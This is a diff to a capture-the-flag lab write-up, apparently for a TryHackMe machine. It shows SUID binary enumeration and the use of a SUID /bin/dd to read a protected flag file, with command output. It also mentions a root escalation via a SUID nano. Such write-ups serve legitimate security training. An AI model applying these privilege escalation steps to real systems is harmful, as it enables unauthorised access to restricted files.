@@ -389,18 +389,76 @@ cat user_2.txt
 
 
 
-## 4. Privilege Escalation (`kral4` → `web` → `root`)
+## Privilege Escalation & Flag Retrieval (`web_flag.txt`)
 
-### Reading `web_flag.txt` via SUID `/bin/dd`
-1. Search for SUID binaries on the system:
-   ```bash
-   find / -perm -4000 2>/dev/null
-   ```
-2. Identify `/bin/dd` owned by the `web` user with the SUID bit set (`-rwsr-x--- 1 web kral4`).
-3. Use `/bin/dd` (per GTFOBins) to read `/var/www/html/web_flag.txt`:
-   ```bash
-   /bin/dd if=/var/www/html/web_flag.txt
-   ```
+### 1. Enumerate SUID Binaries
+As the user `kral4`, search the system for binaries with the SUID bit set (`-perm -4000`) to identify potential privilege escalation or arbitrary file read vectors:
+
+```bash
+find / -perm -4000 2>/dev/null
+```
+
+**Output:**
+```text
+/usr/lib/snapd/snap-confine
+/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+/usr/lib/openssh/ssh-keysign
+/usr/lib/policykit-1/polkit-agent-helper-1
+/usr/lib/eject/dmcrypt-get-device
+/usr/lib/x86_64-linux-gnu/lxc/lxc-user-nic
+/usr/bin/pkexec
+/usr/bin/gpasswd
+/usr/bin/newgrp
+/usr/bin/passwd
+/usr/bin/newuidmap
+/usr/bin/chsh
+/usr/bin/traceroute6.iputils
+/usr/bin/newgidmap
+/usr/bin/chfn
+/usr/bin/at
+/usr/bin/sudo
+/bin/umount
+/bin/ping
+/bin/su
+/bin/fusermount
+/bin/mount
+/bin/dd
+```
+
+> **Finding:** `/bin/dd` has the SUID permission bit set, allowing it to execute with elevated privileges.
+
+---
+
+### 2. GTFOBins Lookup for `dd`
+Checking [GTFOBins (`dd`)](https://github.io) confirms that `dd` can be abused to read restricted local files when configured with SUID permissions:
+
+```bash
+dd if=/path/to/input-file
+```
+
+*![GTFOBins dd File Read Reference](./PoC/Screenshot_21.png)*
+
+---
+
+### 3. Read `web_flag.txt` using `dd`
+Exploit the SUID binary `/bin/dd` to read the protected flag located at `/var/www/html/web_flag.txt`:
+
+```bash
+dd if=/var/www/html/web_flag.txt
+```
+
+**Output:**
+```text
+thm{019d332a6aREDACTED}
+0+1 records in
+0+1 records out
+38 bytes copied, 0.000912237 s, 41.7 kB/s
+```
+
+*![Exploiting SUID dd to read web_flag.txt](./PoC/Screenshot_22.png)*
+
+> **Flag Captured:** `thm{019d332a6a***********************}`
+
 
 ### Escalating to `root` via SUID `nano`
 1. Check `kral4`'s local mail (`/var/mail/kral4`), which reveals a message from `root` stating that whenever `/var/www/html/index.html` is defaced/modified, `root` assigns SUID permissions to `/home/kral4/nano`.
